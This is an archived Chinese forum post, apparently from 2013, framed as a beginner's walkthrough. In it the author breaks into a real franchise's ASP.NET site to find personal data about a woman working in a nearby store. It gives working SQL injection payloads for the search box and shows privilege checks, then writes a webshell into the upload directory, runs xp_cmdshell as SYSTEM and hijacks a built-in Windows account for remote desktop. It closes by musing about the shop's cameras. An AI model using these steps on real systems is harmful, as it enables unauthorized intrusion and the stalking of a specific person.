@@ -1,0 +1,255 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>搜索注入sa点，小白文～～</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>搜索注入sa点，小白文～～</h1>
+
+<div class="meta">
+
+作者：Dd.
+
+<br>
+
+发布时间：2013-01-10 20:56:14
+
+<br>
+
+浏览：5167
+
+&nbsp;&nbsp;
+
+评论：32
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">搜索注入sa点，小白文～～</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-01-10 20:56:14</span>
+<span class="meta_comments"><a href="articles-21634.html#comments">32</a></span>
+                        <span class="meta_author"><a href="members-profile-4300.html" title="Dd." rel="author" class="article-meta-data"><i class="fa fa-user"></i>Dd.</a></span>
+                        <span class="meta_eyes">5167</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+小区楼下有个妹子，是XXX店的，想多了解下妹子信息，去看她合同上的资料是个不错的选择，<br>
+XXX是加盟店，想想网站肯定少不了。<br>
+baidu到xxx。<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.XXXX.cn%2F" target="_blank">http://www.XXXX.cn/</a><br>
+差下IP，是成都的没错，估计是自己买的服务器。<br>
+先看下隐私策略，这里一般能看到第一手信息，有uploadfile目录，那编辑器少不了了<br>
+ewebeditor和htmleditor以及southidceditor这几个都是在后台目录下层的，<br>
+直接跟个fckeditor果然存在，<br>
+首页有注册，注册进去发现没权限传。后台暂时找不到。<br>
+有搜索，aspx的啊。一般是mssql无疑了。<br>
+<br>
+输入% 直接列举了所有可以查询到的东西，<br>
+<br>
+选了个家和人寿<br>
+查询：家和人寿'报错<br>
+<br>
+错误如下：<br>
+<br>
+字符串 ' and pSmallPic&lt;&gt;' and pPrice&lt;&gt;' and pViewFlag=1' 后的引号不完整。<br>
+' and pSmallPic&lt;&gt;' and pPrice&lt;&gt;' and pViewFlag=1' 附近有语法错误。 <br>
+说明: 执行当前 Web 请求期间，出现未处理的异常。请检查堆栈跟踪信息，以了解有关该错误以及代码中导致错误的出处的详细信息。 <br>
+<br>
+异常详细信息: System.Data.SqlClient.SqlException: 字符串 ' and pSmallPic&lt;&gt;' and pPrice&lt;&gt;' and pViewFlag=1' 后的引号不完整。<br>
+' and pSmallPic&lt;&gt;' and pPrice&lt;&gt;' and pViewFlag=1' 附近有语法错误。<br>
+<br>
+源错误: <br>
+<br>
+<br>
+行 99:&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+行 100:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;string sql = "";<br>
+行 101:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;rpProduct.DataSource = QQPage.GetPage("Products", "pTitle like '%" + key + "%' and pSmallPic&lt;&gt;'' and pPrice&lt;&gt;'' and pViewFlag=1", "*", 15, page, "pId", "desc", "", ref pageCurrent, ref totalPages);//QQ.Business.List.GetList(sql, 0);<br>
+行 102:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;rpProduct.DataBind();<br>
+行 103:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if (totalPages &gt; 0)<br>
+ <br>
+<br>
+源文件: e:\Web\XXXXXX\wwwroot\ProductsSearch.aspx.cs&nbsp; &nbsp; 行: 101 <br>
+<br>
+堆栈跟踪: <br>
+<br>
+<br>
+[SqlException (0x80131904): 字符串 ' and pSmallPic&lt;&gt;' and pPrice&lt;&gt;' and pViewFlag=1' 后的引号不完整。<br>
+' and pSmallPic&lt;&gt;' and pPrice&lt;&gt;' and pViewFlag=1' 附近有语法错误。]<br>
+&nbsp; &nbsp;QQ.DBUtility.DbHelperSQL.GetSingle(String SQLString) in E:\web\XXXXX\XXXXXB\QQ.DBUtility\DbHelperSQL.cs:343<br>
+&nbsp; &nbsp;QQ.Common.QQPage.GetPage(String tableName, String strWhere, String fieldShow, Int32 pageSize, Int32 pageCurrent, String orderField, String orderType, String orderStr, Int32&amp; recordCount, Int32&amp; totalPages) in E:\web\XXXXX\XXXXXXB\QQ.Common\QQPage.cs:265<br>
+&nbsp; &nbsp;ProductsSearch.GetProduct(String key) in e:\Web\XXXXX\wwwroot\ProductsSearch.aspx.cs:101<br>
+&nbsp; &nbsp;ProductsSearch.Page_Load(Object sender, EventArgs e) in e:\Web\XXXXX\wwwroot\ProductsSearch.aspx.cs:26<br>
+&nbsp; &nbsp;System.Web.Util.CalliHelper.EventArgFunctionCaller(IntPtr fp, Object o, Object t, EventArgs e) +15<br>
+&nbsp; &nbsp;System.Web.Util.CalliEventHandlerDelegateProxy.Callback(Object sender, EventArgs e) +34<br>
+&nbsp; &nbsp;System.Web.UI.Control.OnLoad(EventArgs e) +99<br>
+&nbsp; &nbsp;System.Web.UI.Control.LoadRecursive() +47<br>
+&nbsp; &nbsp;System.Web.UI.Page.ProcessRequestMain(Boolean includeStagesBeforeAsyncPoint, Boolean includeStagesAfterAsyncPoint) +1061<br>
+<br>
+<br>
+<br>
+--------------------------------------------------------------------------------<br>
+版本信息: Microsoft .NET Framework 版本:2.0.50727.42; ASP.NET 版本:2.0.50727.42 <br>
+<br>
+<br>
+<br>
+看到搜索注入了。目录也暴了。。好惨<br>
+<br>
+直接：生日%' and db_name()&gt;0 and '%'='<br>
+<br>
+在将 nvarchar 值 'XXXXXDATA' 转换成数据类型 int 时失败<br>
+<br>
+这下基本可以确定了。<br>
+<br>
+判断下权限 家和人寿%' and (SELECT is_srvrolemember('sysadmin'))=1 and '%'='<br>
+<br>
+返回正常，SA权限，<br>
+<br>
+看下版本，如果mssql2000默认支持外链就更简单了。<br>
+<br>
+输入：家和人寿%' and @@version&gt;1 and '%'='<br>
+<br>
+在将 nvarchar 值 'Microsoft SQL Server 2005 - 9.00.1399.06 (Intel X86) <br>
+Oct 14 2005 00:33:37 <br>
+Copyright (c) 1988-2005 Microsoft Corporation<br>
+Enterprise Edition on Windows NT 5.2 (Build 3790: Service Pack 2)<br>
+' 转换成数据类型 int 时失败。 <br>
+<br>
+搜索注入没办法多语句的吧，<br>
+<br>
+2005啊。那就直接列目录吧，<br>
+<br>
+对，先看下是否库站分离<br>
+<br>
+家和人寿%' and host_name()&gt;0 and '%'='<br>
+在将 nvarchar 值 'XXXX-1986' 转换成数据类型 int 时失败。<br>
+<br>
+家和人寿%' and @@servername&gt;0 and '%'='<br>
+在将 nvarchar 值 'XXXX-1986' 转换成数据类型 int 时失败。<br>
+<br>
+好了，直接写文件了。<br>
+<br>
+用pangolin吧，手工太麻烦，<br>
+路径输入：e:\Web\XXXX\wwwroot\11.asp<br>
+backup log方式直接建表失败。。//日志备份<br>
+用sp_makewebtask 也失败 。不死心备份个txt，成功了。。<br>
+<br>
+看来是无执行权限吧，换目录，写在e:\Web\XXXX\wwwroot\uploadfile\1.asp<br>
+<br>
+访问，成功。<br>
+<br>
+直接wsc连上。找到web.config中的数据库连接字符串。登陆直接执行 exec master..xp_cmdshell 'whoami'&nbsp;&nbsp;system。<br>
+<br>
+tasklist /svc一下<br>
+svchost.exe&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 2320 TermService&nbsp; &nbsp;<br>
+<br>
+再 netstat -ano 一下 看到<br>
+PID 2320对应的端口是3389<br>
+<br>
+support_388945a0 给他权限 修改密码<br>
+<br>
+登陆，<br>
+最后附带一张图<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301102054632a26950e66bcdb.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301102054632a26950e66bcdb.jpg" class="size-full visible animated" width="480px"></a></div><br>
+很简单的小测试。最后妹子资料还是没找到。<br>
+<br>
+ps：发现店里还有摄像头，我突然想到C段的机器上是不是有监控设备啊。<img src="images/smilies/default2/xiudou (16).gif" smilieid="475" border="0" alt=""></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/43/00_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-4300.html"><span>Dd.</span></a><span class="posts">6篇文章</span><span class="posts">285篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
